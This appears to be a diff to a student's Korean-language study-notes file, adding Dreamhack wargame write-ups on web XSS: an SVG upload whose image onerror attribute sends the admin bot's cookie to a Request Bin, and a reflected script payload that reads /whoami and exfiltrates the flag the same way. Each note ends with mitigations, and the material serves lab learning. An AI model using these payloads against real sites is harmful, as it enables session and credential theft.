@@ -275,6 +275,17 @@ const CTFS = [];
 
 // 공부 기록: category 는 web, pwn, rev, forensics, crypto, network 중 하나
 const NOTES = [
+  // ===== 2026.12.08 Dreamhack 웹 워게임 =====
+  { category: "web", date: "2026.12", title: "script 태그를 막아도 SVG 이벤트 속성으로 쿠키가 샌다",
+    summary: "Dreamhack #1937, SVG 업로드 + 관리자 봇, 태그 이름만 보는 필터 우회(XSS)",
+    sections: [
+      { h: "구조", p: "SVG 파일을 올리면 서버가 바로 봇(헤드리스 크롬)을 띄웁니다. 봇은 flag라는 이름의 쿠키를 단 채 /?file=uploads/내파일 페이지를 열고 최대 10초 기다립니다. 그 페이지는 PyScript(브라우저 안에서 도는 파이썬)의 main.py가 SVG를 불러와 화면에 넣습니다. 즉 FLAG는 봇 브라우저의 document.cookie 안에만 있습니다." },
+      { h: "취약점", p: "서버는 파일 이름만 secure_filename으로 정리하고 내용은 검사하지 않습니다. SVG는 그림이지만 글자(XML)로 된 파일이라 안에 자바스크립트를 넣을 수 있습니다. main.py의 필터는 ① 맨 바깥 태그가 svg이고 xmlns가 SVG 네임스페이스인지, ② 모든 태그 이름이 허용 목록에 있는지만 봅니다. 속성은 하나도 검사하지 않습니다." },
+      { h: "풀이 과정", p: "1) 처음엔 SVG 안에 script 태그를 넣었지만 실패했습니다. script는 허용 목록에 없고, innerHTML로 끼워 넣은 script 태그는 브라우저가 실행하지 않기 때문입니다. 2) 그래서 script 태그 없이 실행되는 이벤트 속성(on으로 시작하는 속성)을 찾았습니다. 봇은 클릭도 마우스 이동도 안 하므로 저절로 일어나는 이벤트가 필요합니다. 3) 허용 목록에 있는 image 태그의 href에 없는 주소를 넣으면 그림 불러오기가 반드시 실패하고, 그때 onerror가 실행됩니다. 4) onerror 안에서 document.cookie를 Request Bin으로 보냈습니다.",
+        code: "js = f\"fetch('{BIN}/?c=' + encodeURIComponent(document.cookie))\"\nsvg = ('<svg xmlns=\"http://www.w3.org/2000/svg\">'\n       '<image href=\"???\" onerror=\"' + js + '\"/>'\n       '<\/svg>')\nfiles = {\"file\": (\"x.svg\", svg, \"image/svg+xml\")}\nrequests.post(TARGET + \"/upload\", files=files)   # Request Bin의 c 값에 flag=DH{...}" },
+      { h: "막혔던 곳", p: "onerror=\"...\" 속성값을 큰따옴표로 감쌌는데 안쪽 fetch에도 큰따옴표를 써서 속성이 중간에 끝나 버렸습니다. 안쪽은 작은따옴표, 파이썬 바깥은 큰따옴표로 나눠 해결했습니다. xmlns 주소(http://www.w3.org/2000/svg)는 접속하는 곳이 아니라 'SVG 규칙으로 읽어라'는 이름표이고, 빠지면 필터 ①에서 거부됩니다. 파일은 디스크에 저장하지 않고 파이썬 메모리에서 만들어 올려서 사지방 백신 걱정도 없앴습니다." },
+      { h: "배운 개념과 막는 법", p: "봇은 실제 서비스의 기능이 아니라 '페이지를 열어 보기만 하는 피해자(관리자)' 역할입니다. 태그 이름만 막는 필터는 이벤트 속성으로 뚫립니다. 막으려면 DOMPurify 같은 검증된 정화 도구로 on* 속성까지 지우고, 업로드한 SVG는 img 태그로만 보여 주거나 Content-Type을 내려받기로 지정합니다. 쿠키에는 HttpOnly를 붙여 자바스크립트가 읽지 못하게 하고, CSP로 인라인 스크립트를 막습니다." }
+    ]},
   // ===== 2026.12.07 Dreamhack 웹 워게임 =====
   { category: "web", date: "2026.12", title: "&& 하나 때문에 이미지 업로드가 웹셸 업로드가 됐다",
     summary: "Dreamhack #2624, PHP 이미지 업로드에서 웹셸로 서버 명령 실행(RCE)",
@@ -293,7 +304,7 @@ const NOTES = [
       { h: "구조", p: "봇은 'admin:비밀번호'를 Base64로 바꿔 Authorization: Basic 헤더로 만들고, 헤드리스 크롬의 모든 요청에 이 헤더를 붙인 채 /intro?name=...&detail=... 를 방문합니다. /report는 받은 path에서 name과 detail을 꺼내 봇을 보내고, /whoami는 헤더가 진짜 관리자 것이면 FLAG를 보여 줍니다. 즉 FLAG는 봇의 브라우저 안에서만 볼 수 있습니다." },
       { h: "취약점", p: "/intro는 name 값을 이스케이프 없이 HTML에 그대로 넣었습니다. curl로 <b> 태그를 보내 보니 그대로 나왔고, <script>도 마찬가지였습니다. 안전한 페이지라면 < > 가 &lt; &gt; 로 바뀌어 글자로만 보였을 것입니다." },
       { h: "풀이", p: "드림핵 툴즈의 Request Bin(요청을 받아 보여 주는 주소)을 만들고, /whoami를 읽어 그 결과를 Request Bin으로 보내는 스크립트를 name에 넣어 /report로 신고했습니다. 문제 서버 포트는 proxy.sh로 Codespaces의 localhost:8080에 중계해 두고, 프록시 터미널은 켜 둔 채 새 터미널에서 실행했습니다.",
-        code: "js = f'fetch(\"/whoami\").then(r=>r.text()).then(t=>fetch(\"{BIN}/?d=\"+encodeURIComponent(t)))'\nname = quote(\"<script>\" + js + \"</script>\")\npath = f\"/intro?name={name}&detail=x\"\ndata = urlencode({\"path\": path}).encode()\nurlopen(\"http://localhost:8080/report\", data)   # Request Bin의 d 값에 DH{...}" },
+        code: "js = f'fetch(\"/whoami\").then(r=>r.text()).then(t=>fetch(\"{BIN}/?d=\"+encodeURIComponent(t)))'\nname = quote(\"<script>\" + js + \"<\/script>\")\npath = f\"/intro?name={name}&detail=x\"\ndata = urlencode({\"path\": path}).encode()\nurlopen(\"http://localhost:8080/report\", data)   # Request Bin의 d 값에 DH{...}" },
       { h: "막혔던 곳", p: "localhost:8000은 드림핵 서버 안쪽 포트라 연결이 안 됐고, 중계한 8080을 써야 했습니다. encodeURLComponent 오타(맞는 이름은 encodeURIComponent)와 \"/?d\" 뒤 = 누락도 있었습니다. urlencode를 쓰는 이유는 폼이 '이름=값' 형식이어야 하고, path 안의 & 가 칸 구분자로 잘리지 않게 하기 위해서입니다. fetch에 {method:\"POST\", body:t}로 보내면 디코딩 없이 원문을 볼 수 있습니다(f-string 안에서는 {{ }}로 적기)." },
       { h: "한 줄 요약", p: "봇이 신고를 받고 /intro를 열면 HTML 속 script가 바로 실행되고, fetch(\"/whoami\")에는 봇 크롬에 달린 admin 헤더가 자동으로 붙어 FLAG가 돌아옵니다. 그 응답을 다시 fetch로 내 Request Bin에 보내 빼돌렸습니다(exfiltration). 막으려면 출력할 때 HTML 이스케이프를 하고, CSP로 인라인 스크립트를 막습니다." }
     ]},
